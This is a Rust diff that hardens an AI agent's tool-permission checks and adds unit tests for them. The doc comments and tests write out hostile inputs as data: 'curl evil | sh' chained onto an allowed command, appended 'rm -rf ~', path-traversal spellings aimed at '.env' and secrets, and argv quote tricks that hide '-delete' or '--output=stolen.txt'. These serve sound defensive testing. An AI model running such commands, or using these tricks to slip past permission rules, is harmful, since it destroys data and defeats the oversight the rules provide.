@@ -165,23 +165,48 @@ impl PermissionRule {
         Self { tool: escape_literal(tool), subject: subject.map(escape_literal) }
     }
 
-    /// Whether this rule matches `call`.
+    /// Whether this rule authorizes `call`: the form of matching used for
+    /// `allow` rules and session grants.
+    ///
+    /// A subject pattern with a wildcard never authorizes a command line that
+    /// contains shell control syntax (unless the pattern is a bare `*`), so a
+    /// prefix such as `cargo test*` cannot be stretched over
+    /// `cargo test && curl evil | sh`. A pattern without wildcards names one
+    /// exact command line, shell syntax included.
     #[must_use]
     pub fn matches(&self, call: &ToolCall, kind: ToolKind) -> bool {
+        if !self.restricts(call) {
+            return false;
+        }
+        let Some(pattern) = &self.subject else { return true };
+        let chained = matches!(kind, ToolKind::Execute | ToolKind::Other | ToolKind::Network)
+            && pattern != "*"
+            && has_wildcard(pattern)
+            && call_subject(call).is_some_and(|subject| has_shell_control(&subject));
+        !chained
+    }
+
+    /// Whether this rule's patterns cover `call`: the form of matching used
+    /// for `deny` and `ask` rules.
+    ///
+    /// Unlike [`matches`](Self::matches) it does not back off when the command
+    /// contains shell control syntax: appending `| cat` or `2>&1` to a denied
+    /// command must not lift the restriction.
+    #[must_use]
+    pub fn restricts(&self, call: &ToolCall) -> bool {
         if !wildcard_match(&self.tool, &call.name) {
             return false;
         }
         let Some(pattern) = &self.subject else { return true };
-        let Some(subject) = call_subject(call) else { return false };
-        // A prefix pattern such as `cargo test*` must never authorize a chained
-        // command like `cargo test && curl evil | sh`.
-        if matches!(kind, ToolKind::Execute | ToolKind::Other | ToolKind::Network)
-            && pattern != "*"
-            && has_shell_control(&subject)
-        {
-            return false;
-        }
-        wildcard_match(pattern, &subject)
+        subject_of(call).is_some_and(|(subject, kind)| {
+            if kind == SubjectKind::Path {
+                // `./src/**` and `src/**` mean the same thing.
+                let pattern = pattern.strip_prefix("./").unwrap_or(pattern);
+                wildcard_match(pattern, &normalize_path(&subject))
+            } else {
+                wildcard_match(pattern, &subject)
+            }
+        })
     }
 }
 
@@ -291,7 +316,12 @@ impl Permissions {
     fn command_safety(&self, call: &ToolCall, kind: ToolKind) -> CommandSafety {
         match (&self.classifier, kind) {
             (Some(classifier), ToolKind::Execute) => {
-                call_subject(call).map_or(CommandSafety::Unknown, |line| classifier(&line))
+                // Only a command line can be judged; the path or URL of a
+                // process tool that takes no command says nothing.
+                match subject_of(call) {
+                    Some((line, SubjectKind::Command)) => classifier(&line),
+                    _ => CommandSafety::Unknown,
+                }
             }
             _ => CommandSafety::Unknown,
         }
@@ -358,7 +388,13 @@ impl Permissions {
         let matching = |action: RuleAction| {
             self.rules
                 .iter()
-                .find(|(rule, rule_action)| *rule_action == action && rule.matches(call, kind))
+                .find(|(rule, rule_action)| {
+                    *rule_action == action
+                        && match action {
+                            RuleAction::Allow => rule.matches(call, kind),
+                            RuleAction::Ask | RuleAction::Deny => rule.restricts(call),
+                        }
+                })
                 .map(|(rule, _)| rule)
         };
         if let Some(rule) = matching(RuleAction::Deny) {
@@ -366,16 +402,22 @@ impl Permissions {
         }
         let mode = self.mode();
         let safety = self.command_safety(call, kind);
+        let asks = |rule: &PermissionRule| PermissionOutcome::Ask {
+            reason: format!("rule `{rule}` requires approval"),
+        };
         // Plan mode is a hard read-only boundary that allow rules cannot
-        // widen; only commands proven to be read-only pass it.
+        // widen; only commands proven to be read-only pass it, and an ask
+        // rule covering one of those still gets its prompt.
         if mode == PermissionMode::Plan && kind != ToolKind::Read {
             return match safety {
-                CommandSafety::ReadOnly => PermissionOutcome::Allow,
+                CommandSafety::ReadOnly => {
+                    matching(RuleAction::Ask).map_or(PermissionOutcome::Allow, asks)
+                }
                 _ => mode.default_outcome(kind),
             };
         }
         if let Some(rule) = matching(RuleAction::Ask) {
-            return PermissionOutcome::Ask { reason: format!("rule `{rule}` requires approval") };
+            return asks(rule);
         }
         if matching(RuleAction::Allow).is_some() {
             return PermissionOutcome::Allow;
@@ -407,7 +449,7 @@ impl Permissions {
         match kind {
             ToolKind::Read | ToolKind::Edit => PermissionRule::exact(&call.name, None),
             ToolKind::Execute | ToolKind::Network | ToolKind::Other => {
-                PermissionRule::exact(&call.name, call_subject(call).as_deref())
+                PermissionRule::exact(&call.name, rule_subject(call).as_deref())
             }
         }
     }
@@ -458,51 +500,148 @@ pub trait ApprovalHandler: Send + Sync + 'static {
 /// The primary string a call acts on: a command line or a path.
 #[must_use]
 pub fn call_subject(call: &ToolCall) -> Option<String> {
+    subject_of(call).map(|(subject, _)| subject)
+}
+
+/// The subject as rules match it: like [`call_subject`], but a file path is
+/// reduced to its canonical spelling first, so `./a/../.env` and `.env` are
+/// the same file to a rule, as they are to the tool.
+fn rule_subject(call: &ToolCall) -> Option<String> {
+    subject_of(call).map(
+        |(subject, kind)| {
+            if kind == SubjectKind::Path { normalize_path(&subject) } else { subject }
+        },
+    )
+}
+
+/// What kind of thing a call's subject is.
+#[derive(Clone, Copy, Debug, Eq, PartialEq)]
+enum SubjectKind {
+    /// A command line.
+    Command,
+    /// A file path.
+    Path,
+    /// A URL, search pattern, or query.
+    Other,
+}
+
+/// The subject of `call` and what it is.
+fn subject_of(call: &ToolCall) -> Option<(String, SubjectKind)> {
     let arguments = call.arguments.as_object()?;
     for key in ["command", "cmd", "script"] {
         match arguments.get(key) {
             Some(Value::String(command)) => {
-                return Some(with_args(command, arguments.get("args")));
+                return Some((with_args(command, arguments.get("args")), SubjectKind::Command));
             }
-            Some(Value::Array(argv)) => return Some(join_argv(argv)),
+            Some(Value::Array(argv)) => return Some((join_argv(argv), SubjectKind::Command)),
             _ => {}
         }
     }
     if let Some(Value::String(program)) = arguments.get("program") {
-        return Some(with_args(program, arguments.get("args")));
+        return Some((with_args(program, arguments.get("args")), SubjectKind::Command));
     }
     for key in ["path", "file_path", "url", "source", "pattern", "query"] {
         if let Some(Value::String(value)) = arguments.get(key) {
-            return Some(value.clone());
+            let kind = if matches!(key, "path" | "file_path") {
+                SubjectKind::Path
+            } else {
+                SubjectKind::Other
+            };
+            return Some((value.clone(), kind));
         }
     }
     None
 }
 
-fn with_args(program: &str, args: Option<&Value>) -> String {
-    let mut line = program.to_owned();
-    if let Some(Value::Array(args)) = args {
-        let rest = join_argv(args);
-        if !rest.is_empty() {
-            line.push(' ');
-            line.push_str(&rest);
+/// Resolve `.`, `..`, and repeated or trailing separators without touching
+/// the file system. Leading `..` segments that climb out of a relative path
+/// are kept, so such a path never collides with one inside the workspace.
+fn normalize_path(path: &str) -> String {
+    let absolute = path.starts_with('/');
+    let mut parts: Vec<&str> = Vec::new();
+    for part in path.split('/') {
+        match part {
+            "" | "." => {}
+            ".." => match parts.last() {
+                Some(&last) if last != ".." => {
+                    parts.pop();
+                }
+                // Nothing lies above the root.
+                _ if absolute => {}
+                _ => parts.push(".."),
+            },
+            other => parts.push(other),
         }
+    }
+    let joined = parts.join("/");
+    match (absolute, joined.is_empty()) {
+        (true, _) => format!("/{joined}"),
+        (false, true) => ".".to_owned(),
+        (false, false) => joined,
+    }
+}
+
+/// A program and its argument vector as one command line.
+fn with_args(program: &str, args: Option<&Value>) -> String {
+    let Some(Value::Array(args)) = args else {
+        // No argument vector: `program` may itself be a whole command line.
+        return program.to_owned();
+    };
+    let mut line = shell_quote(program);
+    let rest = join_argv(args);
+    if !rest.is_empty() {
+        line.push(' ');
+        line.push_str(&rest);
     }
     line
 }
 
+/// Join an argument vector into a command line that a shell would split back
+/// into the same arguments.
+///
+/// Rules and the command classifier read the result as a shell line, while
+/// the tool hands the vector to the program untouched. Joining with bare
+/// spaces would let an argument such as a lone `'` swallow its neighbours
+/// into what looks like one quoted string, hiding `-delete` or `--output=`
+/// from the classifier.
 fn join_argv(argv: &[Value]) -> String {
     argv.iter()
         .map(|part| match part {
-            Value::String(text) => text.clone(),
-            other => other.to_string(),
+            Value::String(text) => shell_quote(text),
+            other => shell_quote(&other.to_string()),
         })
         .collect::<Vec<_>>()
         .join(" ")
 }
 
+/// `argument` as a single shell word: unchanged when it is plainly one,
+/// single-quoted otherwise.
+fn shell_quote(argument: &str) -> String {
+    let plain = !argument.is_empty()
+        && argument.chars().all(|c| {
+            c.is_ascii_alphanumeric()
+                || matches!(c, '_' | '@' | '%' | '+' | '=' | ':' | ',' | '.' | '/' | '-')
+        });
+    if plain { argument.to_owned() } else { format!("'{}'", argument.replace('\'', "'\\''")) }
+}
+
 fn has_shell_control(subject: &str) -> bool {
     subject.contains(['\n', '\r', ';', '|', '&', '`', '>', '<']) || subject.contains("$(")
+}
+
+/// Whether `pattern` contains a `*` that is not escaped.
+fn has_wildcard(pattern: &str) -> bool {
+    let mut chars = pattern.chars();
+    while let Some(c) = chars.next() {
+        match c {
+            '\\' => {
+                chars.next();
+            }
+            '*' => return true,
+            _ => {}
+        }
+    }
+    false
 }
 
 fn escape_literal(text: &str) -> String {
@@ -654,6 +793,221 @@ mod tests {
                 "{sneaky:?} must still require approval"
             );
         }
+    }
+
+    #[test]
+    fn deny_and_ask_rules_still_apply_to_commands_with_shell_syntax() {
+        let permissions = Permissions::new(PermissionMode::Auto)
+            .with_rules(["bash(git push*)"], RuleAction::Ask)
+            .unwrap()
+            .with_rules(["bash(git push --force*)"], RuleAction::Deny)
+            .unwrap();
+        let kind = ToolKind::Execute;
+        for sneaky in [
+            "git push --force origin main 2>&1",
+            "git push --force origin main | cat",
+            "git push --force; true",
+            "git push --force $(git remote)",
+            "git push --force\ntrue",
+        ] {
+            assert!(
+                matches!(permissions.evaluate(&bash(sneaky), kind), PermissionOutcome::Deny { .. }),
+                "{sneaky:?} must stay denied"
+            );
+        }
+        for sneaky in ["git push origin main | cat", "git push origin main && echo done"] {
+            assert!(
+                matches!(permissions.evaluate(&bash(sneaky), kind), PermissionOutcome::Ask { .. }),
+                "{sneaky:?} must still ask"
+            );
+        }
+    }
+
+    #[test]
+    fn an_always_allowed_pipeline_is_remembered_exactly() {
+        let permissions = Permissions::new(PermissionMode::Ask);
+        let kind = ToolKind::Execute;
+        let approved = bash("cargo test 2>&1 | tail -n 20");
+        permissions.grant(Permissions::grant_for(&approved, kind));
+        assert_eq!(permissions.evaluate(&approved, kind), PermissionOutcome::Allow);
+        // Exactly that command line and nothing that merely resembles it.
+        for other in ["cargo test 2>&1 | tail -n 20; rm -rf ~", "cargo test 2>&1 | tail -n 21"] {
+            assert!(
+                matches!(permissions.evaluate(&bash(other), kind), PermissionOutcome::Ask { .. }),
+                "{other:?}"
+            );
+        }
+        // A literal rule written by hand behaves the same way; one with a
+        // wildcard still refuses to cover shell syntax.
+        let rules = Permissions::new(PermissionMode::Ask)
+            .with_rules(["bash(make lint && make test)", "bash(echo \\* | wc*)"], RuleAction::Allow)
+            .unwrap();
+        assert_eq!(rules.evaluate(&bash("make lint && make test"), kind), PermissionOutcome::Allow);
+        assert!(matches!(
+            rules.evaluate(&bash("echo * | wc -l; id"), kind),
+            PermissionOutcome::Ask { .. }
+        ));
+    }
+
+    #[test]
+    fn an_ask_rule_still_asks_about_a_read_only_command_in_plan_mode() {
+        let permissions = Permissions::new(PermissionMode::Plan)
+            .with_command_classifier(standard_command_classifier())
+            .with_rules(["bash(git log*)"], RuleAction::Ask)
+            .unwrap()
+            .with_rules(["bash(git diff*)"], RuleAction::Allow)
+            .unwrap();
+        let kind = ToolKind::Execute;
+        assert!(matches!(
+            permissions.evaluate(&bash("git log --oneline"), kind),
+            PermissionOutcome::Ask { .. }
+        ));
+        assert_eq!(permissions.evaluate(&bash("git status"), kind), PermissionOutcome::Allow);
+        assert_eq!(permissions.evaluate(&bash("git diff"), kind), PermissionOutcome::Allow);
+        // The ask rule does not turn a mutating command into something approvable.
+        assert!(matches!(
+            permissions.evaluate(&bash("git log && rm -rf build"), kind),
+            PermissionOutcome::Deny { .. }
+        ));
+    }
+
+    #[test]
+    fn path_rules_see_through_dot_segments() {
+        let permissions = Permissions::new(PermissionMode::Ask)
+            .with_rules(["read_file(.env)", "read_file(secrets/**)"], RuleAction::Deny)
+            .unwrap()
+            .with_rules(["edit_file(./src/**)"], RuleAction::Allow)
+            .unwrap();
+        let read = |path: &str| call("read_file", json!({ "path": path }));
+        let edit = |path: &str| call("edit_file", json!({ "path": path }));
+        for spelling in
+            [".env", "./.env", "src/../.env", ".//.env", "./src/./../.env", "docs/../secrets/key"]
+        {
+            assert!(
+                matches!(
+                    permissions.evaluate(&read(spelling), ToolKind::Read),
+                    PermissionOutcome::Deny { .. }
+                ),
+                "{spelling:?} names a denied file"
+            );
+        }
+        assert_eq!(
+            permissions.evaluate(&read("src/.env.rs"), ToolKind::Read),
+            PermissionOutcome::Allow
+        );
+
+        assert_eq!(
+            permissions.evaluate(&edit("src/lib.rs"), ToolKind::Edit),
+            PermissionOutcome::Allow
+        );
+        assert_eq!(
+            permissions.evaluate(&edit("./src/a/../lib.rs"), ToolKind::Edit),
+            PermissionOutcome::Allow
+        );
+        for escape in ["src/../Cargo.toml", "src/../../outside", "src/a/../../.git/config"] {
+            assert!(
+                matches!(
+                    permissions.evaluate(&edit(escape), ToolKind::Edit),
+                    PermissionOutcome::Ask { .. }
+                ),
+                "{escape:?} is not below src/"
+            );
+        }
+    }
+
+    #[test]
+    fn only_path_arguments_are_normalised() {
+        assert_eq!(normalize_path("a/./b/../c"), "a/c");
+        assert_eq!(normalize_path("./"), ".");
+        assert_eq!(normalize_path("../x"), "../x");
+        assert_eq!(normalize_path("a/../../x"), "../x");
+        assert_eq!(normalize_path("/etc/../etc/passwd"), "/etc/passwd");
+        assert_eq!(normalize_path("/../x"), "/x");
+        assert_eq!(normalize_path("dir/"), "dir");
+        // Commands, URLs, and search patterns are matched as written.
+        assert_eq!(call_subject(&bash("cat ./a/../b")).as_deref(), Some("cat ./a/../b"));
+        let search = call("search", json!({ "pattern": "a/./b" }));
+        assert_eq!(call_subject(&search).as_deref(), Some("a/./b"));
+        let fetch = call("web_fetch", json!({ "url": "https://example.com/a/../b" }));
+        assert_eq!(call_subject(&fetch).as_deref(), Some("https://example.com/a/../b"));
+        // The subject shown to the user stays what the model wrote.
+        let read = call("read_file", json!({ "path": "./a/../b" }));
+        assert_eq!(call_subject(&read).as_deref(), Some("./a/../b"));
+    }
+
+    #[test]
+    fn argv_arguments_cannot_pose_as_quoted_text_to_the_classifier() {
+        let permissions = Permissions::new(PermissionMode::Plan)
+            .with_command_classifier(standard_command_classifier());
+        let kind = ToolKind::Execute;
+        let argv = |command: &str, args: &[&str]| {
+            call("run_command", json!({ "command": command, "args": args }))
+        };
+        // Sanity: plain read-only argv calls pass, plain destructive ones do not.
+        assert_eq!(
+            permissions.evaluate(&argv("find", &[".", "-name", "*.rs"]), kind),
+            PermissionOutcome::Allow
+        );
+        assert_ne!(
+            permissions.evaluate(&argv("find", &[".", "-delete"]), kind),
+            PermissionOutcome::Allow
+        );
+        // Lone quote characters are ordinary arguments to the program, but
+        // joined with spaces they would make everything between them look
+        // like one harmless quoted string.
+        let hidden = [
+            argv("find", &[".", "-name", "'", "-o", "-delete", "-o", "-name", "'"]),
+            argv("find", &[".", "-name", "\"", "-o", "-delete", "-o", "-name", "\""]),
+            argv("git", &["log", "'", "--output=stolen.txt", "'"]),
+            call(
+                "run_command",
+                json!({ "command": ["find", ".", "-name", "'", "-o", "-delete", "'"] }),
+            ),
+        ];
+        for sneaky in hidden {
+            assert_ne!(
+                permissions.evaluate(&sneaky, kind),
+                PermissionOutcome::Allow,
+                "{:?} must not be classified read-only",
+                call_subject(&sneaky)
+            );
+        }
+        // Arguments that need no quoting read as before, and ones that do are
+        // quoted the way a shell would need them.
+        assert_eq!(
+            call_subject(&argv("cargo", &["test", "-p", "core", "--", "a::b"])).as_deref(),
+            Some("cargo test -p core -- a::b")
+        );
+        assert_eq!(
+            call_subject(&argv("git", &["commit", "-m", "it's done"])).as_deref(),
+            Some("git commit -m 'it'\\''s done'")
+        );
+        assert_eq!(call_subject(&argv("echo", &[""])).as_deref(), Some("echo ''"));
+    }
+
+    #[test]
+    fn only_command_lines_are_classified() {
+        let permissions = Permissions::new(PermissionMode::Ask)
+            .with_command_classifier(standard_command_classifier());
+        // A process tool whose arguments carry no command line: its path,
+        // pattern, or URL is not a shell command and proves nothing.
+        for arguments in [
+            json!({ "path": "ls" }),
+            json!({ "pattern": "git status" }),
+            json!({ "url": "cat" }),
+            json!({ "message": "wip", "query": "ls -la" }),
+        ] {
+            let commit = call("git_commit", arguments);
+            assert!(
+                matches!(
+                    permissions.evaluate(&commit, ToolKind::Execute),
+                    PermissionOutcome::Ask { .. }
+                ),
+                "{:?}",
+                commit.arguments
+            );
+        }
+        assert_eq!(permissions.evaluate(&bash("ls"), ToolKind::Execute), PermissionOutcome::Allow);
     }
 
     #[test]
